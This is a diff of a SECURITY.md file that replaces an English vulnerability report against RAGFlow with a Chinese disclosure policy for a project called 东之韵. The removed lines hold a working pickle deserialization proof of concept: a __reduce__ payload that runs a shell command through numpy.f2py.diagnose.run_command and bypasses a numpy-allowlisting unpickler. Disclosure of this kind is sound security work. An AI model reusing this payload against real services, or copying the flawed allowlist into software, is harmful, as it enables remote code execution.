@@ -1,74 +1,72 @@
-# Security Policy
+# 东之韵安全漏洞报告政策
 
-## Supported Versions
+## 支持范围
 
-Use this section to tell people about which versions of your project are
-currently being supported with security updates.
+本政策适用于本仓库中的东之韵前端、后端、Docker Compose 配置和默认安全配置。第三方组件（例如 Elasticsearch、MySQL、MinIO、Redis、Node.js 或 Python 依赖）的漏洞，应同时按照上游项目的安全政策报告；如果漏洞通过东之韵的集成方式产生实际影响，也请在报告中说明。
 
-| Version | Supported          |
-|---------|--------------------|
-| <=0.7.0 | :white_check_mark: |
+| 版本 | 支持情况 |
+| --- | --- |
+| 最新稳定版本 | ✅ 接受安全修复 |
+| 当前维护分支 `new` | ✅ 接受安全修复 |
+| 其他历史版本 | ⚠️ 仅在仍影响最新版本时评估 |
 
-## Reporting a Vulnerability
+## 如何报告漏洞
 
-### Branch name
+### 公开仓库
 
-main
+请优先使用 GitHub 仓库的 **Security → Report a vulnerability** 私密报告入口。如果该入口尚未启用，请先联系仓库维护者获取私密报告渠道；不要通过公开 Issue、Pull Request、讨论区或社交媒体披露未修复漏洞。
 
-### Actual behavior
+### 内部部署
 
-The restricted_loads function at [api/utils/__init__.py#L215](https://github.com/infiniflow/ragflow/blob/main/api/utils/__init__.py#L215) is still vulnerable leading via code execution.
-The main reason is that the numpy module has a numpy.f2py.diagnose.run_command function to directly execute commands, but the restricted_loads function allows users to import functions in the numpy module.
+企业或本地部署发现问题时，请通过组织内部的安全联系人或项目维护者私密转交，并注明“东之韵安全漏洞”。不得把密码、API Key、客户数据、生产日志或可直接利用的攻击载荷发送到公开渠道。
 
+## 报告内容
 
-### Steps to reproduce
+为了便于快速确认，请尽量提供：
 
+1. 漏洞简要描述和潜在影响，例如未授权访问、敏感信息泄露、权限提升或远程代码执行。
+2. 受影响的版本、Git 提交号、部署方式和相关配置；请先脱敏。
+3. 可重复的最小验证步骤。验证应使用测试数据和非破坏性操作。
+4. 必要的请求示例、错误信息、日志片段或截图；删除凭据、令牌、个人信息和业务数据。
+5. 已知的临时缓解措施，以及是否怀疑存在在野利用。
 
-**ragflow_patch.py**
+如果报告包含敏感附件，请在私密渠道中传输，并在报告中说明附件是否包含个人数据或生产数据。
 
-```py
-import builtins
-import io
-import pickle
+## 响应流程
 
-safe_module = {
-    'numpy',
-    'rag_flow'
-}
+我们将按照以下目标处理报告：
 
+- **2 个工作日内**确认收到报告；
+- **5 个工作日内**完成初步复现和风险分级，必要时请求补充信息；
+- 对确认的问题建立修复任务，并至少每 **7 个工作日**同步一次处理进展，直到完成修复或给出明确结论；
+- 对正在被利用、影响生产数据或可导致远程代码执行的问题优先处理。
 
-class RestrictedUnpickler(pickle.Unpickler):
-    def find_class(self, module, name):
-        import importlib
-        if module.split('.')[0] in safe_module:
-            _module = importlib.import_module(module)
-            return getattr(_module, name)
-        # Forbid everything else.
-        raise pickle.UnpicklingError("global '%s.%s' is forbidden" %
-                                     (module, name))
+响应时间可能受复现条件、上游组件修复进度和版本兼容性影响。报告人可以在后续沟通中补充信息或撤回尚未公开的报告。
 
+## 风险分级
 
-def restricted_loads(src):
-    """Helper function analogous to pickle.loads()."""
-    return RestrictedUnpickler(io.BytesIO(src)).load()
-```
-Then, **PoC.py**
-```py
-import pickle
-from ragflow_patch import restricted_loads
-class Exploit:
-     def __reduce__(self):
-         import numpy.f2py.diagnose
-         return numpy.f2py.diagnose.run_command, ('whoami', )
+我们会综合可利用性、影响范围、所需权限和数据影响进行分级，通常包括：
 
-Payload=pickle.dumps(Exploit())
-restricted_loads(Payload)
-```
-**Result**
-![image](https://github.com/infiniflow/ragflow/assets/85293841/8e5ed255-2e84-466c-bce4-776f7e4401e8)
+- **严重**：无需认证即可远程执行代码、取得系统控制权或大规模访问敏感数据；
+- **高危**：认证绕过、重要权限提升、跨租户数据访问或高影响数据泄露；
+- **中危**：需要特定权限或条件才能触发，但会造成明显的完整性、机密性或可用性影响；
+- **低危**：影响有限、难以利用，或主要属于安全加固建议。
 
+最终分级可能因部署方式和实际攻击路径调整。
 
-### Additional information
+## 披露原则
 
-#### How to prevent?
-Strictly filter the module and name before calling with getattr function.
+在修复方案可用前，我们会尽量保持报告内容私密，并与报告人协调修复版本、公告时间和技术细节。未经报告人同意，不公开其姓名、联系方式或未公开的复现材料；如报告人希望匿名，请在报告中注明。
+
+修复完成后，我们可能发布安全公告，说明受影响范围、修复版本和缓解措施。公开公告不会包含凭据、个人数据或足以在未修复部署上直接复现的攻击细节。
+
+## 安全使用要求
+
+请勿：
+
+- 访问、修改、删除或导出他人数据；
+- 对生产服务进行压力测试、拒绝服务测试或破坏性验证；
+- 使用真实凭据、个人信息或客户数据构造 PoC；
+- 在问题尚未确认和修复前公开漏洞细节。
+
+在法律允许范围内，对于善意、遵守本政策并避免影响其他用户的安全研究，我们通常不会因该研究本身采取法律追究；对超出授权范围或造成实际损害的行为，不属于本政策覆盖范围。
